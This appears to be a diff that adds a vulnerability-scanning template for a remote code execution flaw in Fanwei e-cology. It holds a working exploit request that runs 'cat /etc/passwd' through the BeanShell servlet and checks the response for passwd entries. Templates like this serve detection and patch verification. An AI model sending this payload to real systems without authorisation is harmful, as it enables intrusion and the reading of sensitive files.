@@ -1,0 +1,29 @@
+id: CNVD-2019-32204
+info:
+  name: Fanwei e-cology <=9.0 - Remote Code Execution
+  severity: critical
+  tags:
+  - cnvd
+  - cnvd2019
+  - fanwei
+  - rce
+  - vuln
+requests:
+- raw:
+  - 'POST /bsh.servlet.BshServlet HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    bsh.script=exec("cat+/etc/passwd");&bsh.servlet.output=raw
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
